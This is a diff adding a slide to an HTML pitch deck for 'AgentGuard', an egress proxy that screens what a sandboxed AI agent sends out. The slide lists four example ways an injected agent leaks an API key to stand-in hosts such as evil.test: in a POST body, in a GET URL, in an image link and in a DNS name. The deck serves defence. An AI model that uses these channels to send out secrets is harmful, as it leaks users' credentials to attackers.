@@ -148,6 +148,16 @@ h1,h2,h3{font-family:'Space Grotesk','Inter','Avenir Next','Segoe UI',Arial,sans
 .q{font-size:160px;font-weight:700;line-height:1;margin:0}
 .repo{font-family:'Space Grotesk','Inter','Avenir Next','Segoe UI',Arial,sans-serif;font-size:56px;font-weight:700;color:#8FA6FF;margin:48px 0 0 0}
 .replay{font-size:32px;color:var(--darksoft);margin:20px 0 0 0}
+
+/* scope: what the checkpoint looks at */
+.sgrid{display:grid;grid-template-columns:1fr 1fr 1fr 1fr;gap:32px;margin-top:72px}
+.scard{border:2px solid var(--line);border-radius:24px;padding:36px;background:#FFFFFF}
+.smethod{display:inline-block;font-family:'Space Grotesk','Inter','Avenir Next','Segoe UI',Arial,sans-serif;font-size:26px;font-weight:700;padding:6px 18px;border-radius:999px;background:#EEF2FF;color:var(--cobalt);margin:0}
+.scard h3{font-size:40px;font-weight:600;line-height:1.15;margin:20px 0 0 0}
+.scode{font-family:'Courier New',monospace;font-size:24px;line-height:1.4;color:var(--bad);margin:20px 0 0 0}
+.soff{display:flex;gap:28px;align-items:baseline;border-top:2px solid var(--line);padding-top:28px;margin-top:96px}
+.soff-label{font-size:32px;font-weight:600;margin:0;white-space:nowrap}
+.soff-item{font-size:32px;color:var(--soft);margin:0}
 </style></head><body><div id='deck'><section id="cover" class="dark" data-transition="fade">
 <div class="cover-icon xicon" role="img" aria-label="Trust"><svg viewBox="0 0 24 24" width="100%" height="100%"><path d='M12 2 4 5v6c0 5 3.4 9.3 8 11 4.6-1.7 8-6 8-11V5l-8-3z' fill='none' stroke='currentColor' stroke-width='2' stroke-linejoin='round'/></svg></div>
 <h1 class="cover-name">AgentGuard</h1>
@@ -191,6 +201,18 @@ h1,h2,h3{font-family:'Space Grotesk','Inter','Avenir Next','Segoe UI',Arial,sans
 <div class="spacer"></div>
 <p class="note" style="width:503px;min-height:91px;text-align:center;transform:translate(581px, 0);box-sizing:border-box;flex:0 0 auto">Plain rules, no AI inside, so there’s nothing to prompt-inject.</p>
 <aside>The agent’s only route out is the proxy. Every request goes through five checks: is the site approved; does the request contain a real secret, even encoded or split up; has the agent read untrusted content, which turns on stricter rules; is it too big or too frequent; and gray-area requests go to a person. It’s deterministic code, not a model, so the attacker can’t talk it out of its rules. DEMO: switch to the visualizer here (docs/attack_visualizer.html), stories 1 and 2.</aside>
+</section>
+
+<section id="scope" data-transition="fade">
+<h2 class="title">It checks everything that leaves, reads included</h2>
+<div class="sgrid">
+<div class="scard in" style="--i:1"><p class="smethod">POST</p><h3>Posting the key</h3><p class="scode">POST collab.test/… body: sk-proj-…</p></div>
+<div class="scard in" style="--i:2"><p class="smethod">GET</p><h3>A key in a link</h3><p class="scode">GET evil.test/?key=sk-proj-…</p></div>
+<div class="scard in" style="--i:3"><p class="smethod">IMAGE</p><h3>A key in a picture</h3><p class="scode">evil.test/img.png?k=sk-proj-…</p></div>
+<div class="scard in" style="--i:4"><p class="smethod">DNS</p><h3>A key in a name</h3><p class="scode">sk-proj-….evil.test</p></div>
+</div>
+<div class="soff in" style="--i:6"><p class="soff-label">Not checked:</p><p class="soff-item">reading .env inside the sandbox</p><p class="soff-item">·</p><p class="soff-item">the agent’s thinking or its answer to you</p></div>
+<aside>AgentGuard reads every request that tries to leave the sandbox, whatever the method, plus every DNS lookup. Reads leak too: a GET can carry the key in its URL, an image link in the answer is a GET when your chat loads it, and a DNS lookup can carry the key in the name. Each card is a real attack from the experiment. What it doesn’t look at: anything that stays inside, like reading .env, and the agent’s reasoning or the answer it shows you. It works at the HTTP level, not raw TCP; the Docker network has no other exit, so it doesn’t need to. Think of it as a mail room: it can’t read the agent’s mind, but every envelope going out gets opened and checked, and the building has no other door.</aside>
 </section>
 
 <section id="watch" data-transition="fade">
